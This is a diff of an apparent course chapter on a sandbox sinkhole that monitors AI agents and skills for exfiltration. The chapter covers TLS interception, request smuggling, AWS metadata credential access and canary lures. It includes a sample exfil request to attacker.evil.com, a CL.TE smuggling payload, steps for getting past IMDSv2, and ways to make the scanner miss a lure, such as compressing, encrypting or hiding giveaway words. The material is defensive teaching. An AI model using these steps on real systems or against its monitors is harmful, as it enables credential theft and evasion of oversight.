@@ -8,7 +8,7 @@
   <meta name="theme-color" content="#F3EFE6">
   <meta name="apple-mobile-web-app-capable" content="yes">
   <meta name="apple-mobile-web-app-title" content="Tesseract">
-  <title>Network Isolation, Sinkhole, TLS 1.2/1.3, HTTP Smuggling &amp; IMDSv1/v2 · Tesseract Academy</title>
+  <title>Network Isolation, Sinkhole, TLS 1.3 (RFC 8446), Request Smuggling, IMDSv2 &amp; Lure Math · Tesseract Academy</title>
   <link rel="icon" type="image/svg+xml" href="../icon.svg">
   <link rel="manifest" href="../manifest.webmanifest">
   <link rel="stylesheet" href="../styles.css">
@@ -20,7 +20,7 @@
 
   <header class="masthead">
     <div class="masthead-brand">
-      <span class="masthead-code">MONOGRAPH // CHAPTER 06 // NETWORK ISOLATION, TLS &amp; CLOUD LURES</span>
+      <span class="masthead-code">MONOGRAPH // CHAPTER 06 // NETWORK, CRYPTOGRAPHY &amp; LURE MATH</span>
       <a class="masthead-title" href="index.html">Tesseract Academy</a>
     </div>
     <div class="masthead-actions">
@@ -80,152 +80,180 @@
       <article class="chapter-plate" aria-labelledby="main-heading">
         <header>
           <div class="plate-index">
-            <span>CHAPTER 06 // NETWORK ISOLATION, TLS &amp; CLOUD LURES · ~30 MIN READ</span>
+            <span>CHAPTER 06 // NETWORK, CRYPTOGRAPHY &amp; LURE MATH · ~45 MIN DEEP READ</span>
             <button type="button" class="ctrl-btn" data-mark-done="ders-06" aria-pressed="false">Mark chapter read</button>
           </div>
-          <h1 id="main-heading" tabindex="-1">Network Isolation, Sinkhole, TLS 1.2/1.3, HTTP Smuggling &amp; IMDSv1/v2</h1>
-          <p class="chapter-question">How to inspect encrypted HTTPS exfiltration with zero outbound bytes—covering CONNECT/SNI/memfd TLS, HTTP smuggling, AWS 169.254.169.254 SSRF, and 3-alignment Base64 lure scanning.</p>
+          <h1 id="main-heading" tabindex="-1">Network Isolation, Sinkhole, TLS 1.3 (RFC 8446), Request Smuggling, IMDSv2 &amp; Lure Math</h1>
+          <p class="chapter-question">--unshare-net vs veth/iptables TCB, TLS 1.3 1-RTT ECDHE handshake, CONNECT==SNI==Host invariant, HTTP/1.1 CL.TE/TE.CL Smuggling, why AWS IMDSv2 fails against code-executing agents, and Base64 mod-3 alignment math.</p>
         </header>
         
         <div class="objectives-plate">
   <div class="callout-label">What You Will Master in This Chapter</div>
   <ul>
-    <li>Trace the full zero-egress path: network-isolated cage → loopback bridge → Unix socket → IP-less sinkhole service.</li>
-    <li>Walk through HTTP <code>CONNECT</code> and TLS 1.2/1.3 handshakes (<code>ClientHello</code>, <code>SNI</code>, <code>ALPN</code>, X.509 verification, certificate pinning).</li>
-    <li>Identify HTTP Request Smuggling / <code>CONNECT</code> early-data bypasses and Slowloris DoS defenses.</li>
-    <li>Contrast <strong>AWS IMDSv1 vs. IMDSv2</strong> and explain why 3-alignment Base64/hex/URL-decode scanning is required for realistic canary detection.</li>
+    <li>Prove why <code>--unshare-net</code> + Unix-socket bridge yields a dramatically smaller TCB than <code>veth + bridge + iptables</code>.</li>
+    <li>Trace the <strong>TLS 1.3 (RFC 8446)</strong> 1-RTT ECDHE handshake, <code>SNI</code>, <code>ALPN</code>, the RFC 6066 IPv4 literal rule, and Tesseract's <code>CONNECT == SNI == inner Host</code> invariant (<code>src/sinkhole_tls.py</code>).</li>
+    <li>Dissect wire-level <strong>HTTP/1.1 Request Smuggling (<code>CL.TE</code> / <code>TE.CL</code>)</strong> and <code>connect_early_data</code> attacks.</li>
+    <li>Explain <strong>AWS IMDSv1 vs IMDSv2</strong> (<code>PUT</code> token + IP <code>TTL=1</code>), why code-executing agents trivially defeat IMDSv2, and the <strong>Base64 mod-3 alignment theorem + encrypted covert-channel bound</strong> (<code>src/lures.py</code>).</li>
   </ul>
 </div>
         <nav class="chapter-toc" aria-label="In this chapter">
   <p class="chapter-toc-title">Sections in This Chapter</p>
   <ol>
-    <li><a href="#sinkhole-philosophy">1. Beyond Cutting the Cord: Why Sinkhole Mode Matters</a></li>
-    <li><a href="#tls-handshake">2. HTTP CONNECT & TLS 1.2/1.3 Inspection Anatomy</a></li>
-    <li><a href="#smuggling-slowloris">3. HTTP Request Smuggling & Slowloris Defenses</a></li>
-    <li><a href="#ssrf-imdsv2">4. SSRF & Cloud Metadata: AWS IMDSv1 vs. IMDSv2 ( 169.254.169.254 )</a></li>
-    <li><a href="#lure-math">5. Canary Engineering & Base64 3-Alignment Math</a></li>
-    <li><a href="#exercises-06">6. Worked Review Questions</a></li>
+    <li><a href="#sinkhole-philosophy">1. Network Isolation: Why --unshare-net + Unix Bridge Beats veth + iptables</a></li>
+    <li><a href="#tls-handshake">2. TLS 1.3 (RFC 8446) Handshake, SNI , ALPN & sinkhole_tls.py</a></li>
+    <li><a href="#http-smuggling-en">3. HTTP/1.1 Request Smuggling ( CL.TE / TE.CL ) & connect_early_data</a></li>
+    <li><a href="#ssrf-imdsv2">4. Cloud SSRF & AWS IMDSv1 vs IMDSv2: Why Code-Executing Agents Beat IMDSv2</a></li>
+    <li><a href="#lure-math">5. Lure / Canary Mathematics, Base64 Mod-3 Alignment & Covert-Channel Bounds</a></li>
+    <li><a href="#exercises-06">6. Senior Architecture Design Critiques (Worked Solutions)</a></li>
   </ol>
 </nav>
         
-<h2 id="sinkhole-philosophy">1. Beyond Cutting the Cord: Why Sinkhole Mode Matters</h2>
+<h2 id="sinkhole-philosophy">1. Network Isolation: Why <code>--unshare-net</code> + Unix Bridge Beats <code>veth + iptables</code></h2>
 <p>
-  <code>bwrap --unshare-all</code> strips the cage of every network interface except loopback (<code>127.0.0.1</code>); direct connections fail immediately with <code>ENETUNREACH</code>. Yet during detonation, knowing <em>"it failed to connect"</em> is far weaker than proving <em>"it tried to POST your AWS credentials to <code>evil.example/collect</code>."</em>
+  Standard container networking creates virtual Ethernet pairs (<code>veth</code>), Linux bridges, NAT, and dozens of <code>iptables</code>/<code>nftables</code> rules. From a security standpoint this carries four structural weaknesses: (1) root <code>CAP_NET_ADMIN</code> TCB bloat; (2) <strong>DNS exfiltration</strong> via forgotten UDP/53; (3) forgotten IPv6/ICMP tunnels; and (4) <strong>fail-open drift</strong> if another host firewall daemon flushes tables.
 </p>
 <p>
-  <strong>Sinkhole Mode (<code>K027</code>)</strong> gives us both: the cage stays network-isolated, while <code>HTTP_PROXY</code> / <code>HTTPS_PROXY</code> routes proxy-aware clients through a local bridge (<code>127.0.0.1:8789</code>) and Unix socket into a separate service unit that itself has <strong>verified zero IP sockets</strong>. Every request is inspected, answered with deterministic fixtures, and <strong>zero bytes ever leave the machine</strong>.
+  <strong>Tesseract's Sinkhole Philosophy:</strong> Every sandbox runs with <code>bwrap --unshare-net</code>: zero external interfaces, zero routes, zero DNS resolvers (only isolated loopback). Any allowed gateway/sinkhole traffic travels exclusively across a bind-mounted <strong>Unix Domain Socket</strong> or local bridge into the external Sinkhole / Model Gateway process. Because no kernel route to the Internet exists, fail-open leakage is structurally impossible.
 </p>
 
-<h2 id="tls-handshake">2. HTTP <code>CONNECT</code> &amp; TLS 1.2/1.3 Inspection Anatomy</h2>
+<h2 id="tls-handshake">2. TLS 1.3 (RFC 8446) Handshake, <code>SNI</code>, <code>ALPN</code> &amp; <code>sinkhole_tls.py</code></h2>
+<p>
+  Because modern AI SDKs speak HTTPS exclusively, an HTTP-only sinkhole would see opaque ciphertext. Tesseract's analysis sinkhole (<code>src/sinkhole_tls.py</code>) terminates server-side TLS 1.3 with a per-run ephemeral CA — enforcing strict multi-layer protocol invariants:
+</p>
+
 <figure class="specimen-plate">
-  <figcaption id="spec-tls-flow" class="specimen-caption">
-    <span>PROTOCOL FLOW // CONNECT TUNNEL + SERVER-ONLY TLS INSPECTION (N4)</span>
-    <span class="specimen-tag">CA PRIVATE KEY NEVER ENTERS THE CAGE</span>
+  <figcaption id="spec-tls13-handshake-en" class="specimen-caption">
+    <span>PROTOCOL TRACE // TLS 1.3 (RFC 8446) 1-RTT ECDHE + HTTP CONNECT TUNNEL</span>
+    <span class="specimen-tag">src/sinkhole_tls.py</span>
   </figcaption>
-  <pre role="region" aria-labelledby="spec-tls-flow" tabindex="0"><code>1. Client -&gt; Sinkhole (Plain HTTP):
-   CONNECT api.example.com:443 HTTP/1.1 | Host: api.example.com:443
-   (Early bytes before 200 response -&gt; rejected immediately as connect_early_data!)
-
-2. Sinkhole -&gt; Root CA Signer (Service channel, bounded pool):
-   Signs an ephemeral X.509 leaf certificate for api.example.com.
-   Loaded via os.memfd_create() + /proc/self/fd/N (zero disk writes; closed immediately).
-
-3. Sinkhole -&gt; Client: HTTP/1.1 200 Connection Established
-
-4. TLS 1.2/1.3 Handshake:
-   • ClientHello advertises SNI + ALPN.
-   • sni_callback enforces exact match (DNS target == SNI; IPv4 literal requires empty SNI per RFC 6066).
-   • ALPN negotiates strictly "http/1.1" (blocks HTTP/2 framing complexity).
-   • Client verifies leaf against the per-job public CA bound read-only inside the cage.
-
-5. Decrypted Inner Request:
-   POST /upload HTTP/1.1 | Host: api.example.com | Body: {"token":"AKIA..."}
-   • Inner Host header must match CONNECT host (else inner_host_mismatch).
-   • Path, query, headers, and body scanned for lures -&gt; inner_body finding recorded!</code></pre>
+  <pre role="region" aria-labelledby="spec-tls13-handshake-en" tabindex="0"><code>Agent (Client)                                        Sinkhole Proxy (Server)
+  |                                                              |
+  |--- 1. HTTP CONNECT api.example.com:443 HTTP/1.1 ------------&gt;| [Record CONNECT target]
+  |&lt;-- 2. HTTP/1.1 200 Connection Established -------------------| (Pre-TLS bytes -&gt; connect_early_data REJECT!)
+  |                                                              |
+  |=== TLS 1.3 1-RTT ECDHE Handshake ============================|
+  |--- 3. ClientHello (plaintext!) -----------------------------&gt;|
+  |       · TLS 1.3 supported_versions                           | [Check 1: SNI == CONNECT host?]
+  |       · SNI = "api.example.com" (RFC 6066 IPv4: empty!)      | [Check 2: Select ALPN = ["http/1.1"]]
+  |       · ALPN = ["h2", "http/1.1"]                            | [Cert loaded via os.memfd_create]
+  |       · key_share (X25519 client public key g^a)             |
+  |                                                              |
+  |&lt;-- 4. ServerHello (g^b)                                      |
+  |       {EncryptedExtensions (ALPN="http/1.1")}  [ENCRYPTED]   |
+  |       {Certificate (SAN: DNS:api.example.com)} [ENCRYPTED]   |
+  |       {CertificateVerify (signature)}          [ENCRYPTED]   |
+  |       {Finished (transcript MAC)}              [ENCRYPTED] --|
+  |                                                              |
+  |--- 5. {Finished} + {GET /v1/exfil HTTP/1.1                   |
+  |                     Host: attacker.evil.com} ---------------&gt;| [Check 3: inner Host == CONNECT host?]
+  |                                                              | --&gt; MISMATCH! inner_host_mismatch -&gt; CLOSE!</code></pre>
 </figure>
 
-<p>
-  <strong>Honest limit — Certificate Pinning:</strong> Clients that embed a pinned public-key hash refuse our per-job CA and abort the handshake (<code>tls_handshake_failed</code>). Tesseract records the target hostname and honestly reports that inner content could not be inspected.
-</p>
-
-<h2 id="smuggling-slowloris">3. HTTP Request Smuggling &amp; Slowloris Defenses</h2>
-<div class="attack-plate">
-  <div class="attack-plate-head">Adversary Perspective · Proxy Framing Tricks</div>
-  <ol>
-    <li><strong>Smuggling / Pipelined Second Request:</strong> Sending a second hidden request on the same keep-alive socket or streaming early bytes right behind <code>CONNECT</code> before <code>200</code> can sneak payloads past naive proxies. Tesseract enforces half-close after a plain HTTP request (Phase A1) and rejects <code>connect_early_data</code> (N4).</li>
-    <li><strong>Slowloris Drip Attack:</strong> Sending 1 byte/second to pin server threads. <code>src/bounded_server.py</code> (Phase E3b) enforces concurrent + total connection caps, absolute header/body deadlines, and an independent watchdog timer.</li>
-  </ol>
+<div class="code-bridge">
+  <div class="code-bridge-head">Tesseract Bridge: <code>src/sinkhole_tls.py</code> Protocol Hardening</div>
+  <div class="file-chips"><span class="file-chip">RFC 8446</span><span class="file-chip">RFC 6066</span><span class="file-chip">os.memfd_create</span></div>
+  <ul>
+    <li><strong>Three-Layer Target Invariant (<code>CONNECT == SNI == inner Host</code>):</strong> Defeats domain fronting and proxy/origin desynchronization; any mismatch logs <code>inner_host_mismatch</code> and closes the socket immediately.</li>
+    <li><strong>RFC 6066 §3 IPv4 Literal Handling:</strong> IP literals must not appear in TLS SNI (clients send empty SNI); <code>sinkhole_tls.py</code> validates this cleanly and issues a certificate carrying an <code>IP Address</code> SAN.</li>
+    <li><strong><code>ALPN = ["http/1.1"]</code> &amp; <code>os.memfd_create</code>:</strong> Disables HTTP/2 multiplexing complexity and loads ephemeral private keys from anonymous in-memory descriptors without ever touching disk.</li>
+    <li><strong>Certificate Pinning Boundary:</strong> Binaries with hardcoded trust stores reject the ephemeral CA (<code>tls_handshake_failed</code>), yet traffic still cannot escape <code>--unshare-net</code> and the attempted CONNECT/SNI target is preserved as evidence.</li>
+  </ul>
 </div>
 
-<h2 id="ssrf-imdsv2">4. SSRF &amp; Cloud Metadata: AWS IMDSv1 vs. IMDSv2 (<code>169.254.169.254</code>)</h2>
-<ul>
-  <li><strong>IMDSv1:</strong> A single unauthenticated <code>GET http://169.254.169.254/latest/meta-data/iam/security-credentials/&lt;role&gt;</code> yields temporary cloud IAM credentials—exploitable via trivial GET-only web SSRF.</li>
-  <li><strong>IMDSv2:</strong> Requires first issuing <code>PUT /latest/api/token</code> with header <code>X-aws-ec2-metadata-token-ttl-seconds</code> to mint a session token, then presenting <code>X-aws-ec2-metadata-token</code> on subsequent <code>GET</code>s.</li>
-  <li><strong>Why IMDSv2 alone cannot save AI agents:</strong> Unlike a restricted web fetcher, an agent or skill executing Python/Node/Bash can issue <code>PUT</code> just as easily as <code>GET</code>! That is why Tesseract N6 simulates <code>169.254.169.254</code> directly inside the cage, serving realistic synthetic AWS session tokens that trigger canary alerts if exfiltrated.</li>
-</ul>
-
-<h2 id="lure-math">5. Canary Engineering &amp; Base64 3-Alignment Math</h2>
+<h2 id="http-smuggling-en">3. HTTP/1.1 Request Smuggling (<code>CL.TE</code> / <code>TE.CL</code>) &amp; <code>connect_early_data</code></h2>
 <p>
-  If an attacker concatenates <code>"prefix=" + secret</code> and Base64-encodes the combined buffer, the secret can land at byte offset <code>mod 0</code>, <code>mod 1</code>, or <code>mod 2</code>, producing <strong>three completely distinct Base64 substrings</strong>! <code>src/lures.py</code> therefore generates giveaway-free lures (banning words like <code>fake</code>, <code>honeypot</code>, <code>test</code>, <code>example</code>), creates real offline OpenSSH Ed25519 keypairs with backdated timestamps (<code>N7</code>), and scans plaintext + all 3 Base64 alignments (standard &amp; URL-safe) + hex + 2-round URL-decoded + whitespace-stripped copies (<code>K050</code>)—while redacting raw lure values out of all logs and reports (<code>G064</code>).
+  Whenever two HTTP parsers disagree on message boundaries — typically when a request supplies both <code>Content-Length</code> and <code>Transfer-Encoding: chunked</code> — an attacker can smuggle a second forged request inside the body of the first:
 </p>
 
-<div class="code-bridge">
-  <div class="code-bridge-head">Bridge to Tesseract (Phases N2–N7)</div>
-  <div class="file-chips">
-    <span class="file-chip">src/sinkhole.py</span>
-    <span class="file-chip">src/sinkhole_tls.py</span>
-    <span class="file-chip">src/tls_signer.py</span>
-    <span class="file-chip">src/metadata.py</span>
-    <span class="file-chip">src/lures.py</span>
-  </div>
+<figure class="specimen-plate">
+  <figcaption id="spec-smuggling-en" class="specimen-caption">
+    <span>WIRE-LEVEL EXPLOIT // HTTP/1.1 CL.TE REQUEST SMUGGLING</span>
+    <span class="specimen-tag">RFC 9112 §6.3 STRICT REJECTION</span>
+  </figcaption>
+  <pre role="region" aria-labelledby="spec-smuggling-en" tabindex="0"><code>POST /v1/chat HTTP/1.1\r\n
+Host: gateway.local\r\n
+Content-Length: 44\r\n
+Transfer-Encoding: chunked\r\n
+\r\n
+0\r\n
+\r\n
+POST /admin/grant HTTP/1.1\r\n
+Host: internal\r\n
+\r\n
+
+/* DEFENSE (RFC 9112 §6.3 + Tesseract):
+ * 1) Reject any request containing BOTH Content-Length and Transfer-Encoding (400 + close).
+ * 2) Reject duplicate Content-Length or malformed chunk framing.
+ * 3) Reject pre-handshake pipelined bytes after CONNECT (connect_early_data). */</code></pre>
+</figure>
+
+<h2 id="ssrf-imdsv2">4. Cloud SSRF &amp; AWS IMDSv1 vs IMDSv2: Why Code-Executing Agents Beat IMDSv2</h2>
+<p>
+  Every AWS EC2, GCP, and Azure instance exposes a link-local metadata service at <strong><code>169.254.169.254</code></strong>. After the 2019 Capital One breach (where a single GET SSRF stole temporary IAM role credentials), AWS introduced <strong>IMDSv2</strong>, adding two defenses: (1) a session token obtained via <code>PUT /latest/api/token</code> with <code>X-aws-ec2-metadata-token-ttl-seconds</code>; and (2) an IP packet hop limit of <strong><code>TTL = 1</code></strong> so routed container bridges drop responses before they cross an L3 hop.
+</p>
+
+<div class="callout callout-warning">
+  <div class="callout-label">CRITICAL MISCONCEPTION — DOES IMDSv2 STOP AN AI CODING AGENT?</div>
   <p>
-    Structural unit tests verify that <code>src/sinkhole_tls.py</code> is the only sinkhole module importing <code>ssl</code> and never creates sockets, files, client TLS contexts, or subprocesses.
+    <strong>NO!</strong> IMDSv2 stops blind GET-only web SSRF. An AI agent executing arbitrary Python, bash, or <code>curl</code> simply sends the <code>PUT /latest/api/token</code> request and passes the returned header on the next <code>GET</code> — trivially bypassing IMDSv2 whenever host networking or single-hop routing reaches <code>169.254.169.254</code>. Real containment requires cutting off L3 routing via <code>--unshare-net</code> (while Tesseract's synthetic <code>N6</code> IMDSv2 lure catches any attempt red-handed).
   </p>
 </div>
 
-<h2 id="exercises-06">6. Worked Review Questions</h2>
+<h2 id="lure-math">5. Lure / Canary Mathematics, Base64 Mod-3 Alignment &amp; Covert-Channel Bounds</h2>
+<p>
+  Tesseract plants realistic synthetic lures (<code>src/lures.py</code>): offline-generated valid OpenSSH Ed25519 keys (<code>N7</code>), AWS IMDSv2 session credentials (<code>N6</code>), and <code>.env</code> secrets — validated against a <code>GIVEAWAYS</code> denylist (no <code>FAKE_</code>, <code>DUMMY</code>, or <code>HONEYPOT</code> markers that a clever LLM could spot and evade) and redacted in logs (<code>G064</code>).
+</p>
+<p>
+  <strong>Base64 Mod-3 Alignment Theorem:</strong> Base64 encodes 3 raw bytes (24 bits) into 4 ASCII characters (4 × 6 bits). Consequently, prepending 0, 1, or 2 prefix bytes before a secret <code>S</code> (e.g., <code>base64("x=" + S)</code>) produces <strong>three completely disjoint Base64 core substrings</strong> depending on <code>offset mod 3</code>! Naive <code>b64encode(S)</code> scanning misses 2 out of 3 alignments.
+</p>
+
+<figure class="specimen-plate">
+  <figcaption id="spec-b64-math-en" class="specimen-caption">
+    <span>PROOF // BASE64 MOD-3 ALIGNMENT INVARIANTS</span>
+    <span class="specimen-tag">src/lures.py · 3 ALIGNMENTS × (STD + URLSAFE)</span>
+  </figcaption>
+  <pre role="region" aria-labelledby="spec-b64-math-en" tabindex="0"><code>Secret S = "SECRETKEY" (9 bytes)
+
+Offset ≡ 0 (mod 3):  "SECRETKEY"   -&gt;  "U0VDUkVUS0VZ"
+Offset ≡ 1 (mod 3):  "aSECRETKEY"  -&gt;  "YV"  + "NFQ1JFVEtF"  + "WQ=="
+Offset ≡ 2 (mod 3):  "abSECRETKEY" -&gt;  "YWJ" + "TRUNSRVRLRV" + "k="
+
+/* TESSERACT SOLUTION (src/lures.py):
+ * Precompute all 3 alignment core substrings (trimming boundary-affected chars)
+ * across BOTH standard (+/) and URL-safe (-_) Base64, plus hex, 2-round URL-decode,
+ * and whitespace-stripped streams (K050)! */</code></pre>
+</figure>
+
+<div class="callout">
+  <div class="callout-label">INFORMATION-THEORETIC BOUND — ENCRYPTED COVERT CHANNELS</div>
+  <p>
+    By Shannon's secrecy theorem, if an agent encrypts a lure with AES-GCM/ChaCha20 or compresses it with <code>zlib</code> before exfiltration, the output is computationally indistinguishable from random bytes — <strong>no payload scanner can detect it</strong>. This proves why Tesseract relies on defense-in-depth: <code>--unshare-net</code> prevents real egress, out-of-band <code>fanotify</code> (Chapter 05) records the exact moment the lure file was <em>read</em> before encryption, and future <code>K044</code> kernel taint tracking tracks data flow regardless of cipher.
+  </p>
+</div>
+
+<h2 id="exercises-06">6. Senior Architecture Design Critiques (Worked Solutions)</h2>
+
 <div class="accordion-group">
-  <details>
-    <summary>Question 6.1 — Why load the leaf certificate via <code>memfd_create</code> + <code>/proc/self/fd/N</code> instead of writing <code>/tmp/leaf.pem</code>?</summary>
+<details>
+    <summary>CRITIQUE 6.1 — A developer suggests replacing <code>--unshare-net</code> + sinkhole with <code>iptables -A OUTPUT -p tcp --dport 443 -j ACCEPT</code> and a default <code>DROP</code>. Name three independent security failures in that design.</summary>
     <div class="details-body">
-      <p>
-        <strong>Answer:</strong> The hardened service unit runs in a read-only Wolfi rootfs with no writable scratch area needed; <code>memfd_create</code> keeps key material strictly in RAM with no filesystem pathname and closes it in <code>finally</code> immediately after OpenSSL loads the chain.
-      </p>
-    </div>
-  </details>
-  <details>
-    <summary>Question 6.2 — Why must the sinkhole reject <code>CONNECT bank.example:443</code> when TLS <code>SNI</code> says <code>evil.example</code>?</summary>
+    <p>(1) <strong>Direct 443 Exfiltration:</strong> Any attacker VPS or cloud storage on port 443 receives encrypted exfiltration freely; (2) <strong>Shared CDN / Domain Fronting:</strong> Even IP allowlists cannot separate benign vs hostile tenants behind shared Cloudflare/CloudFront IPs; (3) <strong>Fail-Open &amp; Root TCB:</strong> Requires root <code>CAP_NET_ADMIN</code> and silently fails open if another host daemon flushes firewall rules. <code>--unshare-net</code> removes the route table entirely.</p>
+  </div>
+</details>
+
+<details>
+    <summary>CRITIQUE 6.2 — Why does <code>sinkhole_tls.py</code> independently validate <code>CONNECT host</code>, TLS <code>ClientHello SNI</code>, and decrypted inner HTTP <code>Host</code>?</summary>
     <div class="details-body">
-      <p>
-        <strong>Answer:</strong> That mismatch is classic domain fronting / SNI spoofing—hiding a forbidden destination behind an allowlisted <code>CONNECT</code> header. Enforcing strict <code>CONNECT == SNI == inner Host</code> eliminates proxy-vs-TLS ambiguity.
-      </p>
-    </div>
-  </details>
-  <details>
-    <summary>Question 6.3 — What happens when malware ignores <code>HTTP_PROXY</code> and connects straight to <code>1.1.1.1:443</code>?</summary>
+    <p>Each lives in a separate protocol layer. Attackers intentionally split them (domain fronting and proxy/origin desync) to pass an allowlisted outer <code>CONNECT</code>/<code>SNI</code> while routing the inner HTTP request to an unauthorized backend. Requiring strict equality across all three (plus RFC 6066 empty-SNI handling for IP literals) closes every cross-layer spoofing path.</p>
+  </div>
+</details>
+
+<details>
+    <summary>CRITIQUE 6.3 — If an adversary splits a lure secret with whitespace/newlines (<code>"A K I A ..."</code>), double-URL-encodes it (<code>%2541</code>), or runs <code>zlib.compress()</code> on it, which of those does <code>src/lures.py</code> catch — and which layer catches the rest?</summary>
     <div class="details-body">
-      <p>
-        <strong>Answer:</strong> Because the cage is in an isolated network namespace (<code>--unshare-net</code>), the kernel immediately returns <code>ENETUNREACH</code> so zero packets escape. However, proxy-bypassing attempts do not appear in the sinkhole log—capturing them is the exact purpose of the planned Phase F7 eBPF <code>connect()</code> sensor.
-      </p>
-    </div>
-  </details>
-  <details>
-    <summary>Further Study — Interactive Labs &amp; Illustrated TLS</summary>
-    <div class="details-body">
-      <ul class="support-list">
-        <li>
-          <span class="support-kind">Interactive Lab</span>
-          <a href="https://portswigger.net/web-security/ssrf" target="_blank" rel="noopener noreferrer">PortSwigger Web Security Academy — SSRF &amp; HTTP Request Smuggling</a>
-          <span class="support-meta">Free hands-on labs for cloud metadata and proxy framing attacks.</span>
-        </li>
-        <li>
-          <span class="support-kind">Visual Guide</span>
-          <a href="https://tls13.xargs.org/" target="_blank" rel="noopener noreferrer">The Illustrated TLS 1.3 Connection</a>
-          <span class="support-meta">Byte-by-byte walkthrough of every TLS 1.3 message.</span>
-        </li>
-      </ul>
-    </div>
-  </details>
+    <p><code>src/lures.py</code> catches whitespace splitting (<code>K050</code> whitespace-stripped scan) and double URL-encoding (2-round URL decode), plus all 3 Base64 alignments and hex. It <strong>cannot</strong> catch <code>zlib.compress()</code> or AES encryption — which is precisely why out-of-band <code>fanotify</code> catches the lure file read before transformation and <code>--unshare-net</code> prevents the compressed/encrypted bytes from ever reaching the real Internet.</p>
+  </div>
+</details>
 </div>
 
         <nav class="pager-bar" aria-label="Chapter navigation">
